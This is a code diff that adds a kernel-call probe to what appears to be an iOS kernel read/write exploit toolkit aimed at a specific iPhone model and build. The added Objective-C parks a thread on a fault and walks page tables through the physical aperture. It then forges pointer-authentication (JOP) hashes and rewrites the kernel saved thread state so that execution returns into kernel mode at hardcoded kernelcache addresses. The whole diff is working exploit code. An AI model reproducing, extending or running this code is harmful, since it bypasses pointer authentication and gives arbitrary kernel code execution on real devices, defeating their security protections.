@@ -23,6 +23,7 @@
 #import <stdarg.h>
 #import <stdatomic.h>
 #import <signal.h>
+#import <sys/mman.h>
 #import <sys/proc.h>
 #import <sys/sysctl.h>
 #import <sys/ucontext.h>
@@ -13196,4 +13197,712 @@ BOOL krw_duo_five_icon_demo(krw_log_block_t logger, NSError **error) {
 BOOL krw_duo_memory_probe(krw_log_block_t logger, NSError **error) {
     return RCRunDuoRemoteCall(NO, NO, YES, NO, YES, "SpringBoard", nil, NULL,
                               logger, error);
+}
+
+/*
+ * ---------------------------------------------------------------------------
+ * Kernel-mode saved-state kexec / kcall probe (iPhone14,4 / 24A446, 39-bit)
+ * ---------------------------------------------------------------------------
+ *
+ * This is a controlled extension of the owned-saved-state proof.  The target
+ * thread is parked on a deliberate BAD_ACCESS at 0x401, its kernel
+ * ARM_SAVED_STATE64 is reached through thread->machine.user_state, and the
+ * cooperative PAC signer reproduces the kernel's ml_sign_thread_state JOP-hash
+ * with this task's JOP key.  The saved state is then patched to return to EL1
+ * through exception_return().
+ *
+ * Mode 0: preflight only.  Reproduce the parked thread's existing JOP hash,
+ *         log it, then terminate the parked thread without writing its state.
+ * Mode 1: user redirect proof.  Compute a new JOP hash for a user-mode landing
+ *         function, patch x0/pc/jophash, and resume the thread into that
+ *         landing function (no kernel-mode PC).
+ * Mode 2: kernel sign test.  Build a fake kernel stack and a return
+ *         arm_context_t in user pages mapped through the PAPT physical
+ *         aperture, patch the parked thread's saved state to EL1t at
+ *         ml_sign_thread_state(x0=scratch_alias), and return through
+ *         exception_return().  The kernel function's PACGA result is written
+ *         to the scratch identity mapping and compared with the cooperative
+ *         signer's expected JOP hash.
+ *
+ * Static addresses below are from kernelcache.release.iphone14 (sha256
+ * d99b7719...): ml_sign_thread_state at __TEXT_EXEC+0x5de0c8 entry (0x...a1b10c8)
+ * and exception_return at 0x...a1af84c.  PAPT globals are the 24A446
+ * count-pointer/table-pointer children used by probe77.
+ */
+enum {
+    RCDuoKcallModePreflightOnly = 0,
+    RCDuoKcallModeUserRedirect = 1,
+    RCDuoKcallModeKernelSignTest = 2,
+};
+
+typedef struct {
+    _Atomic int phase;
+    _Atomic uint32_t threadPort;
+} RCDuoKcallTargetContext;
+
+typedef struct {
+    uint64_t pa;
+    uint64_t va;
+    uint64_t pages;
+} RCDuoKcallPaptRange;
+
+static const uint64_t kRCDuoKcallMlSignThreadStateStatic =
+    UINT64_C(0xfffffff00a1b10c8);
+static const uint64_t kRCDuoKcallExceptionReturnStatic =
+    UINT64_C(0xfffffff00a1af84c);
+static const uint64_t kRCDuoKcallPaptCountPtrPtrStatic =
+    UINT64_C(0xfffffff007c63530);
+static const uint64_t kRCDuoKcallPaptTablePtrPtrStatic =
+    UINT64_C(0xfffffff007c63538);
+static const uint32_t kRCDuoKcallCpsrKernelIntrDis = 0x4013c4U;
+
+__attribute__((naked, noinline))
+static void RCDuoKcallTrap(void) {
+    __asm__ volatile(
+        "mov x9, #0x401\n"
+        "ldr x9, [x9]\n"
+        "brk #0\n");
+}
+
+__attribute__((noinline, noreturn))
+static void RCDuoKcallLanding(void *rawContext) {
+    RCDuoKcallTargetContext *context = rawContext;
+    atomic_store_explicit(&context->phase, 3, memory_order_release);
+    pthread_exit(NULL);
+    __builtin_unreachable();
+}
+
+static void *RCDuoKcallTargetThread(void *rawContext) {
+    RCDuoKcallTargetContext *context = rawContext;
+    atomic_store_explicit(&context->threadPort, (uint32_t)mach_thread_self(),
+                          memory_order_relaxed);
+    atomic_store_explicit(&context->phase, 1, memory_order_release);
+    while (atomic_load_explicit(&context->phase,
+                                memory_order_acquire) < 2) {
+        __asm__ volatile("yield");
+    }
+    RCDuoKcallTrap();
+    atomic_store_explicit(&context->phase, -1, memory_order_release);
+    return NULL;
+}
+
+static BOOL RCDuoKcallPhysToKernel(const RCDuoKcallPaptRange *ranges,
+                                   uint32_t rangeCount,
+                                   uint64_t pa, uint64_t *kernelVAOut) {
+    for (uint32_t i = 0; i < rangeCount; ++i) {
+        uint64_t pages = ranges[i].pages;
+        if (pages == 0 || pages > 0x100000) continue;
+        uint64_t span = pages * UINT64_C(0x4000);
+        if (pa < ranges[i].pa) continue;
+        uint64_t off = pa - ranges[i].pa;
+        if (off < span) {
+            uint64_t va = ranges[i].va + off;
+            if (!RCIsKernelPointer(va)) return NO;
+            if (kernelVAOut) *kernelVAOut = va;
+            return YES;
+        }
+    }
+    return NO;
+}
+
+static BOOL RCDuoKcallLoadPaptRanges(uint64_t slide,
+                                      RCDuoKcallPaptRange *ranges,
+                                      uint32_t maxRanges,
+                                      uint32_t *rangeCountOut,
+                                      NSError **error) {
+    uint64_t rawCountPtr = 0, rawTablePtr = 0;
+    if (!RCRead64(kRCDuoKcallPaptCountPtrPtrStatic + slide, &rawCountPtr,
+                  error, @"kcall papt count ptr") ||
+        !RCRead64(kRCDuoKcallPaptTablePtrPtrStatic + slide, &rawTablePtr,
+                  error, @"kcall papt table ptr")) {
+        return NO;
+    }
+    uint64_t countPtr = RCPointerForAccess(rawCountPtr);
+    uint64_t tablePtr = RCPointerForAccess(rawTablePtr);
+    if (!RCIsKernelPointer(countPtr) || !RCIsKernelPointer(tablePtr)) {
+        if (error) *error = RCError(301, [NSString stringWithFormat:
+            @"kcall papt globals invalid countPtr=0x%016llx table=0x%016llx",
+            (unsigned long long)countPtr, (unsigned long long)tablePtr]);
+        return NO;
+    }
+    uint64_t rawCount = 0;
+    if (!RCRead64(countPtr, &rawCount, error, @"kcall papt count")) return NO;
+    uint32_t count = (uint32_t)rawCount;
+    if (count == 0 || count > 64) {
+        if (error) *error = RCError(302, [NSString stringWithFormat:
+            @"kcall papt count invalid %u", count]);
+        return NO;
+    }
+    uint32_t stored = 0;
+    for (uint32_t i = 0; i < count; ++i) {
+        uint64_t ent = tablePtr + (uint64_t)i * 24ULL;
+        uint64_t phys = 0, virtRaw = 0, pages = 0;
+        if (!RCRead64(ent, &phys, error, @"kcall papt pa") ||
+            !RCRead64(ent + 8, &virtRaw, error, @"kcall papt va") ||
+            !RCRead64(ent + 16, &pages, error, @"kcall papt pages")) {
+            return NO;
+        }
+        uint64_t virt = RCCanonicalize(virtRaw);
+        if (!RCIsKernelPointer(virt) || pages == 0 || pages > 0x100000) continue;
+        if (stored >= maxRanges) break;
+        ranges[stored].pa = phys;
+        ranges[stored].va = virt;
+        ranges[stored].pages = pages;
+        ++stored;
+    }
+    if (stored == 0) {
+        if (error) *error = RCError(303, @"kcall papt had no usable ranges");
+        return NO;
+    }
+    if (rangeCountOut) *rangeCountOut = stored;
+    return YES;
+}
+
+static BOOL RCDuoKcallWalkUserPage(const RCDuoKcallPaptRange *ranges,
+                                   uint32_t rangeCount,
+                                   uint64_t pmap, uint64_t userVA,
+                                   uint64_t *paOut, uint64_t *aliasOut,
+                                   NSError **error) {
+    static const uint32_t shifts[3] = { 36, 25, 14 };
+    static const uint64_t masks[3] = { 0x7ULL, 0x7ffULL, 0x7ffULL };
+    const uint64_t tableMask = UINT64_C(0x0000FFFFFFFFC000);
+    uint64_t rawRoot = 0;
+    if (!RCRead64(pmap, &rawRoot, error, @"kcall pmap root")) return NO;
+    uint64_t table = RCCanonicalize(rawRoot);
+    if (!RCIsKernelPointer(table)) {
+        if (error) *error = RCError(304, [NSString stringWithFormat:
+            @"kcall pmap root invalid 0x%016llx raw=0x%016llx",
+            (unsigned long long)table, (unsigned long long)rawRoot]);
+        return NO;
+    }
+    for (int lvl = 0; lvl < 3; ++lvl) {
+        uint64_t idx = (userVA >> shifts[lvl]) & masks[lvl];
+        uint64_t pteAddr = table + idx * 8ULL;
+        uint64_t leaf = 0;
+        if (!RCRead64(pteAddr, &leaf, error,
+                      @"kcall page-table leaf")) return NO;
+        if ((leaf & 3ULL) != 3ULL) {
+            if (error) *error = RCError(305, [NSString stringWithFormat:
+                @"kcall pte lvl%d invalid leaf=0x%016llx va=0x%016llx",
+                lvl, (unsigned long long)leaf, (unsigned long long)userVA]);
+            return NO;
+        }
+        uint64_t nextPA = leaf & tableMask;
+        uint64_t alias = 0;
+        if (!RCDuoKcallPhysToKernel(ranges, rangeCount, nextPA, &alias)) {
+            if (error) *error = RCError(306, [NSString stringWithFormat:
+                @"kcall pte lvl%d pa 0x%016llx has no papt alias",
+                lvl, (unsigned long long)nextPA]);
+            return NO;
+        }
+        if (lvl < 2) {
+            table = alias;
+        } else {
+            if (paOut) *paOut = nextPA;
+            if (aliasOut) *aliasOut = alias;
+            return YES;
+        }
+    }
+    return NO;
+}
+
+BOOL krw_duo_kcall_probe(int mode, krw_log_block_t logger, NSError **error) {
+    if (!krw_duo_remotecall_milestone_is_supported() || !krw_is_ready()) {
+        if (error) *error = RCError(320,
+            @"kcall probe requires ready exact Duo KRW");
+        return NO;
+    }
+    if (mode != RCDuoKcallModePreflightOnly &&
+        mode != RCDuoKcallModeUserRedirect &&
+        mode != RCDuoKcallModeKernelSignTest) {
+        if (error) *error = RCError(321, @"invalid kcall probe mode");
+        return NO;
+    }
+    const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
+    KRWInfo info = krw_info();
+    NSError *opErr = nil;
+    RCDuoKcallTargetContext context = {0};
+    RCDuoDefaultExceptionMessage message = {0};
+    RCDuoThreadState originalState = {0};
+    RCDuoSavedStateHead savedHead = {0};
+    RCDuoSavedStateTail savedTail = {0};
+    RCDuoPACSigner signer;
+    RCInitializePACSigner(&signer);
+    RCDuoKcallPaptRange ranges[32];
+    uint32_t rangeCount = 0;
+    uint8_t savedCtx[0x380];
+    pthread_t pthread = NULL;
+    mach_port_t targetMach = MACH_PORT_NULL;
+    mach_port_t exceptionPort = MACH_PORT_NULL;
+    uint64_t selfProc = 0, selfProcRO = 0, selfTask = 0;
+    uint64_t selfMap = 0, selfPmap = 0;
+    uint64_t kernelThread = 0, savedStateAddress = 0;
+    uint64_t targetRopKey = 0, targetJopKey = 0;
+    uint64_t savedX16 = 0, savedX17 = 0, savedJopHash = 0;
+    uint64_t pageBase = 0, pageSize = 0;
+    uint64_t alias0 = 0, alias1 = 0, alias2 = 0;
+    uint64_t pa0 = 0, pa1 = 0, pa2 = 0;
+    void *mapping = MAP_FAILED;
+    BOOL messageReceived = NO, replied = NO, armed = NO, landed = NO;
+    BOOL stateMatched = NO, hashMatched = NO, hashCheckPassed = NO;
+    BOOL success = NO;
+    uint64_t observedTestHash = 0;
+
+    memset(ranges, 0, sizeof(ranges));
+    memset(savedCtx, 0, sizeof(savedCtx));
+
+    if (!RCResolveProcByPID(getpid(), info.kernelSlide, &selfProc, &opErr) ||
+        !RCReadPointer(selfProc + o->proc_ro, &selfProcRO, &opErr,
+                       @"kcall self proc_ro") ||
+        !RCReadPointer(selfProcRO + 8, &selfTask, &opErr,
+                       @"kcall self task") ||
+        !RCReadPointer(selfTask + o->task_map, &selfMap, &opErr,
+                       @"kcall self map") ||
+        !RCReadPointer(selfMap + o->vm_map_pmap, &selfPmap, &opErr,
+                       @"kcall self pmap")) {
+        goto cleanup;
+    }
+    if (!RCDuoKcallLoadPaptRanges(info.kernelSlide, ranges, 32, &rangeCount,
+                                  &opErr)) {
+        goto cleanup;
+    }
+    pageSize = 0x14000;
+    mapping = mmap(NULL, (size_t)pageSize, PROT_READ | PROT_WRITE,
+                   MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    if (mapping == MAP_FAILED) {
+        opErr = RCError(307, @"kcall mmap failed");
+        goto cleanup;
+    }
+    pageBase = ((uint64_t)(uintptr_t)mapping + 0x3FFFULL) & ~0x3FFFULL;
+    memset((void *)pageBase, 0, 0xC000);
+    __sync_synchronize();
+    if (!RCDuoKcallWalkUserPage(ranges, rangeCount, selfPmap, pageBase,
+                                &pa0, &alias0, &opErr) ||
+        !RCDuoKcallWalkUserPage(ranges, rangeCount, selfPmap, pageBase + 0x4000,
+                                &pa1, &alias1, &opErr) ||
+        !RCDuoKcallWalkUserPage(ranges, rangeCount, selfPmap, pageBase + 0x8000,
+                                &pa2, &alias2, &opErr)) {
+        goto cleanup;
+    }
+    RCLog(logger,
+        @"RC DUO KCALL layout self_proc=0x%016llx task=0x%016llx map=0x%016llx pmap=0x%016llx papt=%u page=0x%016llx pa0=0x%016llx pa1=0x%016llx pa2=0x%016llx alias0=0x%016llx alias1=0x%016llx alias2=0x%016llx",
+        (unsigned long long)selfProc, (unsigned long long)selfTask,
+        (unsigned long long)selfMap, (unsigned long long)selfPmap,
+        rangeCount, (unsigned long long)pageBase,
+        (unsigned long long)pa0, (unsigned long long)pa1,
+        (unsigned long long)pa2, (unsigned long long)alias0,
+        (unsigned long long)alias1, (unsigned long long)alias2);
+    *(volatile uint64_t *)(uintptr_t)(pageBase + 0x40) =
+        UINT64_C(0x1122334455667788);
+    __sync_synchronize();
+    uint64_t canary = 0;
+    if (!RCRead64(alias0 + 0x40, &canary, &opErr, @"kcall papt canary") ||
+        canary != UINT64_C(0x1122334455667788)) {
+        if (!opErr) opErr = RCError(308, [NSString stringWithFormat:
+            @"kcall papt canary mismatch got=0x%016llx",
+            (unsigned long long)canary]);
+        goto cleanup;
+    }
+    *(volatile uint64_t *)(uintptr_t)(pageBase + 0x40) = 0;
+
+    exceptionPort = RCCreateExceptionPort(&opErr);
+    if (!MACH_PORT_VALID(exceptionPort)) goto cleanup;
+    int createResult = pthread_create(&pthread, NULL,
+                                      RCDuoKcallTargetThread, &context);
+    if (createResult != 0 || !pthread) {
+        opErr = RCError(309, [NSString stringWithFormat:
+            @"kcall target pthread_create failed: %d", createResult]);
+        goto cleanup;
+    }
+    for (unsigned tick = 0; tick < 500 &&
+         atomic_load_explicit(&context.phase, memory_order_acquire) < 1;
+         ++tick) {
+        usleep(10000);
+    }
+    targetMach = (mach_port_t)atomic_load_explicit(&context.threadPort,
+                                                   memory_order_acquire);
+    if (!MACH_PORT_VALID(targetMach) ||
+        !RCResolvePortKobject(selfTask, targetMach, &kernelThread, &opErr) ||
+        !RCRead64(kernelThread + o->thread_rop_pid, &targetRopKey, &opErr,
+                  @"kcall target ROP key") ||
+        !RCRead64(kernelThread + o->thread_jop_pid, &targetJopKey, &opErr,
+                  @"kcall target JOP key") ||
+        (targetRopKey | targetJopKey) == 0) {
+        if (!opErr) opErr = RCError(310, @"kcall target thread key validation failed");
+        goto cleanup;
+    }
+    kern_return_t kr = thread_set_exception_ports(targetMach,
+        EXC_MASK_BAD_ACCESS, exceptionPort,
+        EXCEPTION_DEFAULT | MACH_EXCEPTION_CODES, ARM_THREAD_STATE64);
+    if (kr != KERN_SUCCESS) {
+        opErr = RCError(311, [NSString stringWithFormat:
+            @"kcall thread_set_exception_ports failed: 0x%x", kr]);
+        goto cleanup;
+    }
+    RCLog(logger,
+        @"RC DUO KCALL prepared thread=0x%016llx rop=0x%016llx jop=0x%016llx target_port=0x%x",
+        (unsigned long long)kernelThread,
+        (unsigned long long)targetRopKey, (unsigned long long)targetJopKey,
+        targetMach);
+    atomic_store_explicit(&context.phase, 2, memory_order_release);
+    if (!RCWaitDefaultException(exceptionPort, &message, 5000, &opErr,
+                                @"kcall trap")) {
+        goto cleanup;
+    }
+    messageReceived = YES;
+    BOOL validTrap = message.exception == EXC_BAD_ACCESS &&
+        message.codeCount >= 2 && message.code[1] == UINT64_C(0x401);
+    if (!validTrap) {
+        opErr = RCError(312, [NSString stringWithFormat:
+            @"kcall trap mismatch exception=%u code1=0x%016llx",
+            message.exception,
+            message.codeCount >= 2 ? message.code[1] : UINT64_C(0)]);
+        goto cleanup;
+    }
+    mach_msg_type_number_t stateCount = ARM_THREAD_STATE64_COUNT;
+    kr = thread_get_state(message.thread.name, ARM_THREAD_STATE64,
+                          (thread_state_t)&originalState, &stateCount);
+    if (kr != KERN_SUCCESS || stateCount != ARM_THREAD_STATE64_COUNT) {
+        opErr = RCError(313, [NSString stringWithFormat:
+            @"kcall thread_get_state failed: 0x%x count=%u", kr, stateCount]);
+        goto cleanup;
+    }
+    if (!RCReadSavedStateSparse(kernelThread, &savedStateAddress,
+                                &savedHead, &savedTail, &opErr,
+                                @"kcall ARM_SAVED_STATE64")) {
+        goto cleanup;
+    }
+    if (!RCRead(savedStateAddress, savedCtx, sizeof(savedCtx), &opErr,
+                @"kcall full saved context")) {
+        goto cleanup;
+    }
+    memcpy(&savedX16, savedCtx + offsetof(RCDuoSavedState64, x[16]),
+           sizeof(savedX16));
+    memcpy(&savedX17, savedCtx + offsetof(RCDuoSavedState64, x[17]),
+           sizeof(savedX17));
+    memcpy(&savedJopHash, savedCtx + offsetof(RCDuoSavedState64, jophash),
+           sizeof(savedJopHash));
+    stateMatched = RCSparseSavedStateMatchesThreadState(&savedHead,
+                                                        &savedTail,
+                                                        &originalState);
+    if (!stateMatched) {
+        opErr = RCError(314, @"kcall saved state did not match thread state");
+        goto cleanup;
+    }
+    RCLog(logger,
+        @"RC DUO KCALL saved state=0x%016llx pc=0x%016llx lr=0x%016llx sp=0x%016llx cpsr=0x%08x x16=0x%016llx x17=0x%016llx jop=0x%016llx",
+        (unsigned long long)savedStateAddress,
+        (unsigned long long)savedTail.pc, (unsigned long long)savedTail.lr,
+        (unsigned long long)savedTail.sp, savedTail.cpsr,
+        (unsigned long long)savedX16, (unsigned long long)savedX17,
+        (unsigned long long)savedJopHash);
+
+    if (!RCPreparePACSigner(selfTask, targetRopKey, targetJopKey,
+                            &signer, &opErr)) {
+        goto cleanup;
+    }
+    RCDuoJOPHashInputs originalInputs = {
+        .savedState = savedStateAddress,
+        .pc = savedTail.pc,
+        .cpsr = savedTail.cpsr,
+        .lr = savedTail.lr,
+        .x16 = savedX16,
+        .x17 = savedX17,
+    };
+    RCDuoJOPHashInputs duplicateInputs = originalInputs;
+    uint64_t signedFirst = 0, signedSecond = 0;
+    uint64_t computedOriginalHash = 0, computedDuplicateHash = 0;
+    if (!RCComputePACAndJOPHashes(
+            &signer,
+            UINT64_C(0x401), UINT64_C(0x7481000000000000),
+            UINT64_C(0x501), UINT64_C(0x77d3000000000000),
+            &originalInputs, &duplicateInputs,
+            &signedFirst, &signedSecond,
+            &computedOriginalHash, &computedDuplicateHash, &opErr)) {
+        goto cleanup;
+    }
+    hashMatched = computedOriginalHash == savedJopHash;
+    RCLog(logger,
+        @"RC DUO KCALL preflight mode=%d hash_match=%d saved=0x%016llx computed=0x%016llx",
+        mode, hashMatched,
+        (unsigned long long)savedJopHash,
+        (unsigned long long)computedOriginalHash);
+    if (!hashMatched) {
+        opErr = RCError(315,
+            @"kcall cooperative signer did not match the saved-state JOP hash");
+        goto cleanup;
+    }
+    hashCheckPassed = YES;
+    if (mode == RCDuoKcallModePreflightOnly) {
+        success = YES;
+        goto cleanup;
+    }
+
+    uint64_t landingPC = ((uint64_t)(uintptr_t)RCDuoKcallLanding) &
+        kDuoUserVAMask;
+    if (!landingPC) {
+        opErr = RCError(316, @"kcall landing PC was null");
+        goto cleanup;
+    }
+    if (mode == RCDuoKcallModeUserRedirect) {
+        RCDuoJOPHashInputs redirectInputs = originalInputs;
+        redirectInputs.pc = landingPC;
+        uint64_t r1 = 0, r2 = 0, origHashAgain = 0, redirectHash = 0;
+        if (!RCComputePACAndJOPHashes(
+                &signer,
+                UINT64_C(0x401), UINT64_C(0x7481000000000000),
+                UINT64_C(0x501), UINT64_C(0x77d3000000000000),
+                &originalInputs, &redirectInputs,
+                &r1, &r2, &origHashAgain, &redirectHash, &opErr)) {
+            goto cleanup;
+        }
+        if (origHashAgain != savedJopHash || redirectHash == 0) {
+            opErr = RCError(317, @"kcall user redirect hash was invalid");
+            goto cleanup;
+        }
+        if (!RCWriteSavedStateWord(savedStateAddress +
+                                       offsetof(RCDuoSavedState64, x[0]),
+                                   (uint64_t)(uintptr_t)&context,
+                                   &opErr, @"kcall user x0") ||
+            !RCWriteSavedStateWord(savedStateAddress +
+                                       offsetof(RCDuoSavedState64, pc),
+                                   landingPC, &opErr, @"kcall user pc") ||
+            !RCWriteSavedStateWord(savedStateAddress +
+                                       offsetof(RCDuoSavedState64, jophash),
+                                   redirectHash, &opErr,
+                                   @"kcall user jophash")) {
+            goto cleanup;
+        }
+        armed = YES;
+        if (!RCReplyDefaultException(&message, KERN_SUCCESS, &opErr,
+                                     @"kcall user redirect")) {
+            goto cleanup;
+        }
+        replied = YES;
+        RCReleaseDefaultExceptionRights(&message);
+        for (unsigned tick = 0; tick < 500; ++tick) {
+            if (atomic_load_explicit(&context.phase,
+                                     memory_order_acquire) == 3) {
+                landed = YES;
+                break;
+            }
+            usleep(10000);
+        }
+        if (!landed) {
+            opErr = RCError(318,
+                @"kcall user redirect never reached the landing function");
+            goto cleanup;
+        }
+        RCLog(logger,
+            @"RC DUO KCALL user_redirect pass=1 landing=0x%016llx hash=0x%016llx",
+            (unsigned long long)landingPC,
+            (unsigned long long)redirectHash);
+        success = YES;
+        goto cleanup;
+    }
+
+    /* Mode 2: kernel eret -> ml_sign_thread_state -> exception_return -> user. */
+    uint64_t mlSignAddr = kRCDuoKcallMlSignThreadStateStatic +
+        info.kernelSlide;
+    uint64_t exceptionRetAddr = kRCDuoKcallExceptionReturnStatic +
+        info.kernelSlide;
+    const uint64_t testPC = UINT64_C(0x1122334455667788);
+    const uint64_t testCPSR = UINT64_C(0x00000004);
+    const uint64_t testLR = UINT64_C(0x99aabbccddeeff00);
+    const uint64_t testX16 = UINT64_C(0x1111222233334444);
+    const uint64_t testX17 = UINT64_C(0x5555666677778888);
+    memcpy((void *)pageBase, savedCtx, sizeof(savedCtx));
+    uint8_t *returnCtx = (uint8_t *)(uintptr_t)pageBase;
+    uint64_t returnX0 = (uint64_t)(uintptr_t)&context;
+    memcpy(returnCtx + offsetof(RCDuoSavedState64, x[0]),
+           &returnX0, sizeof(returnX0));
+    memcpy(returnCtx + offsetof(RCDuoSavedState64, pc),
+           &landingPC, sizeof(landingPC));
+    RCDuoJOPHashInputs returnInputs = {
+        .savedState = alias0,
+        .pc = landingPC,
+        .cpsr = savedTail.cpsr,
+        .lr = savedTail.lr,
+        .x16 = savedX16,
+        .x17 = savedX17,
+    };
+    RCDuoJOPHashInputs kernelInputs = {
+        .savedState = savedStateAddress,
+        .pc = mlSignAddr,
+        .cpsr = kRCDuoKcallCpsrKernelIntrDis,
+        .lr = exceptionRetAddr,
+        .x16 = 0,
+        .x17 = 0,
+    };
+    uint64_t k1 = 0, k2 = 0, kernelStateHash = 0, returnStateHash = 0;
+    if (!RCComputePACAndJOPHashes(
+            &signer,
+            UINT64_C(0x401), UINT64_C(0x7481000000000000),
+            UINT64_C(0x501), UINT64_C(0x77d3000000000000),
+            &kernelInputs, &returnInputs,
+            &k1, &k2, &kernelStateHash, &returnStateHash, &opErr)) {
+        goto cleanup;
+    }
+    if (kernelStateHash == 0 || returnStateHash == 0) {
+        opErr = RCError(319, @"kcall kernel/return state hash was zero");
+        goto cleanup;
+    }
+    RCDuoJOPHashInputs testInputs = {
+        .savedState = alias1,
+        .pc = testPC,
+        .cpsr = testCPSR,
+        .lr = testLR,
+        .x16 = testX16,
+        .x17 = testX17,
+    };
+    uint64_t t1 = 0, t2 = 0, testExpectedHash = 0, testDuplicateHash = 0;
+    if (!RCComputePACAndJOPHashes(
+            &signer,
+            UINT64_C(0x401), UINT64_C(0x7481000000000000),
+            UINT64_C(0x501), UINT64_C(0x77d3000000000000),
+            &testInputs, &testInputs, &t1, &t2,
+            &testExpectedHash, &testDuplicateHash, &opErr)) {
+        goto cleanup;
+    }
+    if (testExpectedHash == 0) {
+        opErr = RCError(319, @"kcall test hash was zero");
+        goto cleanup;
+    }
+    memcpy(returnCtx + offsetof(RCDuoSavedState64, jophash),
+           &returnStateHash, sizeof(returnStateHash));
+    __sync_synchronize();
+    memset((void *)(uintptr_t)(pageBase + 0x4000), 0, 0x400);
+    uint32_t scratchFlavor = 0x15U;
+    uint32_t scratchCount = 0x4aU;
+    memcpy((void *)(uintptr_t)(pageBase + 0x4000), &scratchFlavor,
+           sizeof(scratchFlavor));
+    memcpy((void *)(uintptr_t)(pageBase + 0x4004), &scratchCount,
+           sizeof(scratchCount));
+
+    uint64_t oldCpsrWord = 0;
+    if (!RCRead64(savedStateAddress + offsetof(RCDuoSavedState64, cpsr),
+                  &oldCpsrWord, &opErr, @"kcall saved cpsr word")) {
+        goto cleanup;
+    }
+    uint64_t newCpsrWord = (oldCpsrWord & UINT64_C(0xffffffff00000000)) |
+        (uint64_t)kRCDuoKcallCpsrKernelIntrDis;
+    uint64_t kernelStackTop = alias2 + 0x3F80ULL;
+    if (!RCWriteSavedStateWord(savedStateAddress +
+                                   offsetof(RCDuoSavedState64, x[0]),
+                               alias1, &opErr, @"kcall arg x0") ||
+        !RCWriteSavedStateWord(savedStateAddress +
+                                   offsetof(RCDuoSavedState64, x[1]),
+                               testPC, &opErr, @"kcall arg x1") ||
+        !RCWriteSavedStateWord(savedStateAddress +
+                                   offsetof(RCDuoSavedState64, x[2]),
+                               testCPSR, &opErr, @"kcall arg x2") ||
+        !RCWriteSavedStateWord(savedStateAddress +
+                                   offsetof(RCDuoSavedState64, x[3]),
+                               testLR, &opErr, @"kcall arg x3") ||
+        !RCWriteSavedStateWord(savedStateAddress +
+                                   offsetof(RCDuoSavedState64, x[4]),
+                               testX16, &opErr, @"kcall arg x4") ||
+        !RCWriteSavedStateWord(savedStateAddress +
+                                   offsetof(RCDuoSavedState64, x[5]),
+                               testX17, &opErr, @"kcall arg x5") ||
+        !RCWriteSavedStateWord(savedStateAddress +
+                                   offsetof(RCDuoSavedState64, x[16]),
+                               0, &opErr, @"kcall hash x16") ||
+        !RCWriteSavedStateWord(savedStateAddress +
+                                   offsetof(RCDuoSavedState64, x[17]),
+                               0, &opErr, @"kcall hash x17") ||
+        !RCWriteSavedStateWord(savedStateAddress +
+                                   offsetof(RCDuoSavedState64, x[21]),
+                               alias0, &opErr, @"kcall return ptr x21") ||
+        !RCWriteSavedStateWord(savedStateAddress +
+                                   offsetof(RCDuoSavedState64, lr),
+                               exceptionRetAddr, &opErr, @"kcall lr") ||
+        !RCWriteSavedStateWord(savedStateAddress +
+                                   offsetof(RCDuoSavedState64, sp),
+                               kernelStackTop, &opErr, @"kcall sp") ||
+        !RCWriteSavedStateWord(savedStateAddress +
+                                   offsetof(RCDuoSavedState64, pc),
+                               mlSignAddr, &opErr, @"kcall pc") ||
+        !RCWriteSavedStateWord(savedStateAddress +
+                                   offsetof(RCDuoSavedState64, cpsr),
+                               newCpsrWord, &opErr, @"kcall cpsr") ||
+        !RCWriteSavedStateWord(savedStateAddress +
+                                   offsetof(RCDuoSavedState64, jophash),
+                               kernelStateHash, &opErr,
+                               @"kcall kernel jophash")) {
+        goto cleanup;
+    }
+    RCLog(logger,
+        @"RC DUO KCALL arm mode=2 ml_sign=0x%016llx exception_return=0x%016llx kernel_hash=0x%016llx return_hash=0x%016llx test_expected=0x%016llx cpsr=0x%08x sp=0x%016llx x21=0x%016llx",
+        (unsigned long long)mlSignAddr,
+        (unsigned long long)exceptionRetAddr,
+        (unsigned long long)kernelStateHash,
+        (unsigned long long)returnStateHash,
+        (unsigned long long)testExpectedHash,
+        kRCDuoKcallCpsrKernelIntrDis,
+        (unsigned long long)kernelStackTop,
+        (unsigned long long)alias0);
+    armed = YES;
+    if (!RCReplyDefaultException(&message, KERN_SUCCESS, &opErr,
+                                 @"kcall kernel sign test")) {
+        goto cleanup;
+    }
+    replied = YES;
+    RCReleaseDefaultExceptionRights(&message);
+    for (unsigned tick = 0; tick < 500; ++tick) {
+        if (atomic_load_explicit(&context.phase,
+                                 memory_order_acquire) == 3) {
+            landed = YES;
+            break;
+        }
+        usleep(10000);
+    }
+    if (!landed) {
+        opErr = RCError(318,
+            @"kcall kernel sign test never reached the landing function");
+        goto cleanup;
+    }
+    memcpy(&observedTestHash,
+           (void *)(uintptr_t)(pageBase + 0x4000 +
+                               offsetof(RCDuoSavedState64, jophash)),
+           sizeof(observedTestHash));
+    BOOL testMatched = observedTestHash == testExpectedHash;
+    RCLog(logger,
+        @"RC DUO KCALL kernel_test landed=1 expected=0x%016llx observed=0x%016llx match=%d",
+        (unsigned long long)testExpectedHash,
+        (unsigned long long)observedTestHash, testMatched);
+    if (testMatched) success = YES;
+    else opErr = RCError(322, @"kcall kernel function hash mismatch");
+
+cleanup: {
+    BOOL terminated = NO;
+    if (messageReceived && !replied && MACH_PORT_VALID(targetMach)) {
+        thread_terminate(targetMach);
+        terminated = YES;
+    }
+    RCReleaseDefaultExceptionRights(&message);
+    if (landed && pthread) {
+        pthread_join(pthread, NULL);
+    } else if (!terminated && MACH_PORT_VALID(targetMach)) {
+        thread_terminate(targetMach);
+        terminated = YES;
+    }
+    if (MACH_PORT_VALID(signer.thread) || signer.cooperativeCreated) {
+        RCDestroyPACSigner(&signer);
+    }
+    if (MACH_PORT_VALID(targetMach)) {
+        mach_port_deallocate(mach_task_self(), targetMach);
+    }
+    if (MACH_PORT_VALID(exceptionPort)) RCDestroyPort(exceptionPort);
+    if (mapping != MAP_FAILED && (!armed || landed)) {
+        munmap(mapping, (size_t)pageSize);
+    }
+    RCLog(logger,
+        @"RC DUO KCALL result mode=%d success=%d hash_ok=%d trap=%d armed=%d landed=%d",
+        mode, success, hashCheckPassed, messageReceived, armed, landed);
+    if (!success && error) {
+        *error = opErr ?: RCError(399, @"kcall probe did not complete");
+    }
+    return success;
+}
 }
